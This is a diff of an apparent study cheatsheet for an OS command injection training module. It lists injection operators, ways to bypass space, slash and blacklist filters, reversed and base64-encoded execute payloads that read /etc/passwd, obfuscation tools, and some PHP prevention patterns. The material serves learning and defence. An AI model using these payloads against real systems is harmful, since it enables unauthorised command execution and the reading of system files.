@@ -41,8 +41,9 @@ Covers OS Command Injection end-to-end: what it is and how it fits OWASP's injec
 ## Tools & Commands
 Official module cheatsheet, extended with commands demonstrated across all 12 sections:
 
-```
 ### Injection Operators
+
+```
 127.0.0.1; whoami                          # semicolon -- both run (NOT in Windows CMD, works in PowerShell)
 127.0.0.1%0a whoami                        # newline -- both run, often not blacklisted
 127.0.0.1 & whoami                         # background -- both run, 2nd output usually shown first
@@ -51,51 +52,78 @@ Official module cheatsheet, extended with commands demonstrated across all 12 se
 || whoami                                  # OR -- 2nd only runs if 1st fails (deliberately break the 1st command)
 127.0.0.1 `whoami`                         # sub-shell (backticks) -- Linux only
 127.0.0.1 $(whoami)                        # sub-shell -- Linux only
+```
 
 ### Bypassing Space Filters
+
+```
 127.0.0.1%0a%09whoami                      # tabs instead of spaces
 127.0.0.1%0a${IFS}whoami                   # $IFS env var (default = space+tab)
 127.0.0.1%0a{ls,-la}                       # bash brace expansion -- auto-inserts spaces
+```
 
 ### Bypassing Slash/Char Filters (Linux)
+
+```
 echo ${PATH:0:1}                            # -> / (env var substring extraction)
 echo ${LS_COLORS:10:1}                      # -> ; (same technique, different var/offset)
 printenv                                     # list all env vars to search for useful characters
+```
 
 ### Bypassing Slash/Char Filters (Windows)
+
+```
 echo %HOMEPATH:~6,-11%                      # CMD substring slice -> \
 $env:HOMEPATH[0]                            # PowerShell char-array indexing -> \
 Get-ChildItem Env:                          # list all env vars (PowerShell)
+```
 
 ### Character Shifting (Linux)
+
+```
 man ascii                                   # find the char immediately before your target in the ASCII table
 echo $(tr '!-}' '"-~'<<<[)                  # shifts [ (91) forward by 1 -> \ (92)
+```
 
 ### Bypassing Blacklisted Commands
+
+```
 w'h'o'am'i                                  # quote insertion -- Linux & Windows, quote count must be even, no mixing types
 w"h"o"am"i                                  # double-quote variant
 who$@ami                                    # Linux only -- positional parameter, count doesn't need to be even
 w\ho\am\i                                   # Linux only -- backslash insertion
+```
 
 ### Advanced Obfuscation -- Case Manipulation
+
+```
 $(tr "[A-Z]" "[a-z]"<<<"WhOaMi")            # case-fold at runtime (avoid using filtered chars like space -- swap for %09)
 $(a="WhOaMi";printf %s "${a,,}")            # alternate case-folding technique
 WhOaMi                                      # Windows CMD/PowerShell -- natively case-insensitive, no trick needed
+```
 
 ### Advanced Obfuscation -- Reversed Commands
+
+```
 echo 'whoami' | rev                         # -> imaohw
 $(rev<<<'imaohw')                           # Linux -- reverse back and execute in a sub-shell
 "whoami"[-1..-20] -join ''                  # PowerShell -- reverse a string
 iex "$('imaohw'[-1..-20] -join '')"         # PowerShell -- reverse back and execute
+```
 
 ### Advanced Obfuscation -- Encoded Commands
+
+```
 echo -n 'cat /etc/passwd | grep 33' | base64              # encode the full payload (avoids filtered chars entirely)
 bash<<<$(base64 -d<<<Y2F0IC9ldGMvcGFzc3dkIHwgZ3JlcCAzMw==)  # decode + execute (uses <<< instead of a filtered pipe)
 [Convert]::ToBase64String([System.Text.Encoding]::Unicode.GetBytes('whoami'))   # Windows: UTF-16LE base64 encode
 echo -n whoami | iconv -f utf-8 -t utf-16le | base64        # same encoding, done from Linux
 iex "$([System.Text.Encoding]::Unicode.GetString([System.Convert]::FromBase64String('dwBoAG8AYQBtAGkA')))"  # decode + execute
+```
 
 ### Evasion Tools
+
+```
 git clone https://github.com/Bashfuscator/Bashfuscator && cd Bashfuscator
 pip3 install setuptools==65 && python3 setup.py install --user
 ./bashfuscator/bin/bashfuscator -c 'cat /etc/passwd' -s 1 -t 1 --no-mangling --layers 1   # short single-layer obfuscated payload
@@ -106,8 +134,11 @@ Import-Module .\Invoke-DOSfuscation.psd1
 Invoke-DOSfuscation
 # SET COMMAND type C:\Users\htb-student\Desktop\flag.txt
 # then: encoding -> 1  (produces an obfuscated CMD one-liner using env-var substring tricks)
+```
 
 ### Prevention (defender-side code patterns)
+
+```
 filter_var($_GET['ip'], FILTER_VALIDATE_IP)                              # PHP: built-in IP format validation
 preg_replace('/[^A-Za-z0-9.]/', '', $_GET['ip'])                         # PHP: whitelist-sanitize to alphanumerics + dot
 escapeshellcmd($input)                                                    # PHP: escape special chars (weaker than sanitization)
